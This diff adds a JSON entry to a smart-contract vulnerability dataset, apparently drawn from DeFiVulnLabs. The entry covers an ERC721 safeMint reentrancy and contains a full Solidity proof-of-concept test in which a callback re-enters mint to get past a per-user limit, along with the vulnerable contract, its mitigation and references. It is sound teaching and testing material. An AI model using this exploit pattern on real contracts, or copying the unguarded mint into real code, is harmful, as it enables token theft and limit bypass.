@@ -1,0 +1,28 @@
+{
+  "id": "defivuln_unprotected_callback_",
+  "slug": "unprotectedcall_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "Unprotected callback - ERC721 SafeMint reentrancy",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [
+    "reentrancy"
+  ],
+  "aliases": [],
+  "description": "The contract ContractTest is exploiting a callback feature to bypass the maximum mint limit set by the MaxMint721 contract. This is achieved by triggering the onERC721Received function, which internally calls the mint function again. Therefore, although MaxMint721 attempts to limit the number of tokens that a user can mint to MAX_PER_USER, the ContractTest contract successfully mints more tokens than this limit. Scenario: This excersise is about a contract that via callback function to mint more",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\nimport \"@openzeppelin/contracts/token/ERC721/extensions/ERC721Enumerable.sol\";\n\n/*\nName: Unprotected callback - ERC721 SafeMint reentrancy\n\nDescription:\nThe contract ContractTest is exploiting a callback feature to bypass the maximum mint limit \nset by the MaxMint721 contract. This is achieved by triggering the onERC721Received function,\nwhich internally calls the mint function again. Therefore, although MaxMint721 attempts \nto limit the number of tokens that a user can mint to MAX_PER_USER, the ContractTest contract \nsuccessfully mints more tokens than this limit. \n\nScenario:\nThis excersise is about a contract that via callback function to mint more NFTs\n\nMitigation:\nFollow check-effect-interaction and use OpenZeppelin Reentrancy Guard.\n\nREF\nhttps://blocksecteam.medium.com/when-safemint-becomes-unsafe-lessons-from-the-hypebears-security-incident-2965209bda2a\nhttps://www.paradigm.xyz/2021/08/the-dangers-of-surprising-code\n\n*/\n\ncontract ContractTest is Test {\n    MaxMint721 MaxMint721Contract;\n    bool complete;\n    uint256 maxMints = 10;\n    address alice = vm.addr(1);\n    address eve = vm.addr(2);\n\n    function testSafeMint() public {\n        MaxMint721Contract = new MaxMint721();\n        MaxMint721Contract.mint(maxMints);\n        console.log(\"Bypassed maxMints, we got 19 NFTs\");\n        assertEq(MaxMint721Contract.balanceOf(address(this)), 19);\n        console.log(\"NFT minted:\", MaxMint721Contract.balanceOf(address(this)));\n    }\n\n    function onERC721Received(\n        address,\n        address,\n        uint256,\n        bytes memory\n    ) public returns (bytes4) {\n        if (!complete) {\n            complete = true;\n            MaxMint721Contract.mint(maxMints - 1);\n            console.log(\"Called with :\", maxMints - 1);\n        }\n        return this.onERC721Received.selector;\n    }\n\n    receive() external payable {}\n}\n\ncontract MaxMint721 is ERC721Enumerable {\n    uint256 public MAX_PER_USER = 10;\n\n    constructor() ERC721(\"ERC721\", \"ERC721\") {}\n\n    function mint(uint256 amount) external {\n        require(\n            balanceOf(msg.sender) + amount <= MAX_PER_USER,\n            \"exceed max per user\"\n        );\n        for (uint256 i = 0; i < amount; i++) {\n            uint256 mintIndex = totalSupply();\n            _safeMint(msg.sender, mintIndex);\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Unprotected-callback.sol",
+    "mitigation": "Follow check-effect-interaction and use OpenZeppelin Reentrancy Guard.",
+    "references": [
+      "https://www.paradigm.xyz/2021/08/the-dangers-of-surprising-code",
+      "https://blocksecteam.medium.com/when-safemint-becomes-unsafe-lessons-from-the-hypebears-security-incident-2965209bda2a"
+    ]
+  }
+}
